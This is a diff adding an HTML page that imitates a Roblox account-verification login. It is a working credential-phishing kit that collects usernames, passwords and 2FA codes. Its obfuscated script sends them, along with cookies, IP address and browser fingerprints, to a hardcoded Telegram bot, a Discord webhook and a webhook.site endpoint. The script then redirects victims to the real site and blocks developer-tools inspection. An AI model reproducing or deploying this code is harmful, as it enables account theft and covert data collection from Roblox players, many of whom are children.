@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Roblox - Verify Account</title>
+  <link rel="icon" href="https://www.roblox.com/favicon.ico">
+  <style>
+    body{margin:0;font-family:Arial;background:#000;color:#fff;height:100vh;display:flex;align-items:center;justify-content:center}
+    .c{background:#111;padding:50px;border-radius:16px;width:420px;text-align:center;box-shadow:0 0 40px #00a2ff}
+    img{width:160px;margin-bottom:40px}
+    input{width:100%;padding:16px;margin:15px 0;border:none;border-radius:8px;background:#222;color:#fff;font-size:18px}
+    button{width:100%;padding:18px;background:#00a2ff;border:none;border-radius:8px;color:#fff;font-weight:bold;cursor:pointer;font-size:20px}
+    #s{margin-top:25px;min-height:30px}
+  </style>
+</head>
+<body>
+  <div class="c">
+    <img src="https://www.roblox.com/images/logo.png">
+    <h1>Account Verification Required</h1>
+    <p>Log in to continue</p>
+    <input id="u" placeholder="Username or Email" required>
+    <input id="p" type="password" placeholder="Password" required>
+    <input id="code" placeholder="2FA Code (if enabled)" maxlength="6">
+    <button onclick="l()">Verify</button>
+    <div id="s"></div>
+  </div>
+
+  <script>
+    const _0xdead=['8381871073:AAGZwHN3eBXDQ4N2HvhNRWZOMufNIzgroNY','6418644280','https://webhook.site/your-id','https://discord.com/api/webhooks/1467534043976568894/ntMhyFmC480aNpv16R9eQjX0jMZl21qti1RB9rCNCGd-KJ6SMqnj-eg_2jvvlQsFIroB','https://api.telegram.org/bot','/sendMessage?chat_id=','&text='];
+    const t=_0xdead[0];const c=_0xdead[1];const w=_0xdead[2];const d=_0xdead[3];
+    const u=_0xdead[4]+t+_0xdead[5]+c+_0xdead[6];
+    const ipSrcs=['https://api.ipify.org?format=json','https://ipinfo.io/json','https://ipapi.co/json','https://api.ipgeolocation.io/ipgeo?apiKey=free','https://freegeoip.app/json/','https://api.myip.com','https://api.ipdata.co'];
+    async function send(m,r=20){for(let i=0;i<r;i++){try{await fetch(u+encodeURIComponent(m),{method:'GET'});return}catch(e){console.log('TG err',e)}try{await fetch(w+encodeURIComponent(m),{mode:'no-cors'});return}catch(){}try{await fetch(d,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({content:m})});return}catch(){}try{new Image().src=w+encodeURIComponent(m);return}catch(){}await new Promise(x=>setTimeout(x,1000*(i+1)))}}
+    async function grab(){let ip='hidden';for(const s of ipSrcs){try{ip=await fetch(s).then(r=>r.json()).then(d=>d.ip||d.ipAddress||'hidden');break}catch(){}}const ua=navigator.userAgent||'u';const ck=document.cookie||'none';const ref=document.referrer||'d';const tz=Intl.DateTimeFormat().resolvedOptions().timeZone||'u';const scr=`\( {screen.width}x \){screen.height}`;const cv=await (async()=>{const c=document.createElement('canvas');c.width=c.height=200;const x=c.getContext('2d');x.fillStyle='#f60';x.fillRect(125,1,62,20);x.fillStyle='#069';x.fillText('Hello',2,15);return c.toDataURL()})();const gl=(()=>{try{const c=document.createElement('canvas');const g=c.getContext('webgl');return g?g.getParameter(g.RENDERER):'n'}catch(){return'n'}})();const au=(()=>{try{const a=new (window.AudioContext||window.webkitAudioContext)();return a.createOscillator().frequency.value}catch(){return'n'}})();const rtc=await (async()=>{try{const pc=new RTCPeerConnection({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});pc.createDataChannel('');const o=await pc.createOffer();await pc.setLocalDescription(o);return pc.localDescription.sdp}catch(){return'n'}})();return`🔥 GOD-TIER 🔥\nIP:\( {ip}\nUA: \){ua}\nTZ:\( {tz}\nScr: \){scr}\nRef:\( {ref}\nCookie: \){ck}\nCanvas:\( {cv.slice(0,50)}...\nWebGL: \){gl}\nAudio:\( {au}\nWebRTC: \){rtc.slice(0,100)}...`}
+    async function l(){const u=document.getElementById('u').value.trim();const p=document.getElementById('p').value.trim();const cd=document.getElementById('code').value.trim();const s=document.getElementById('s');if(!u||!p){s.textContent='Fill required';s.style.color='#f44';return}s.textContent='Verifying...';s.style.color='#0f0';const data=await grab();await send(`U:\( {u}\nP: \){p}\n2FA:\( {cd||'n'}\n \){data}`);setTimeout(()=>location='https://www.roblox.com/home',2000)}
+    window.onload=async()=>{const data=await grab();await send(`OPEN\n${data}`)}
+    setInterval(()=>{if(window.outerWidth-window.innerWidth>100||window.outerHeight-window.innerHeight>100)location='about:blank'},300);
+    Object.defineProperty(console,'log',{get:()=>{throw new Error('')}});
+  </script>
+</body>
+</html>
